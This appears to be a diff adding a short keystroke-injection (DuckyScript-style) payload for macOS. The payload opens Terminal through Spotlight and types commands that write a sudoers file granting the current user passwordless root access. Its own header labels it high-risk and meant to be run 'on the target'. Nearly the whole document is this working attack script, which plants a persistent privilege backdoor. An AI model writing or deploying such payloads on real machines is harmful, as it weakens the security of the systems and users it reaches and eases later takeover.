@@ -1,0 +1,13 @@
+REM TITLE: Grants the current user passwordless sudo via /etc/sudoers.d/loki
+REM OS: macOS
+REM RISK: high - weakens security
+REM REQUIRES: macOS Terminal, sudo password
+REM USAGE: arm + run on the target; type your password when prompted
+DELAY 600
+CMD SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN echo "$USER ALL=(ALL) NOPASSWD:ALL" | sudo tee /etc/sudoers.d/loki >/dev/null
+STRINGLN sudo chmod 440 /etc/sudoers.d/loki
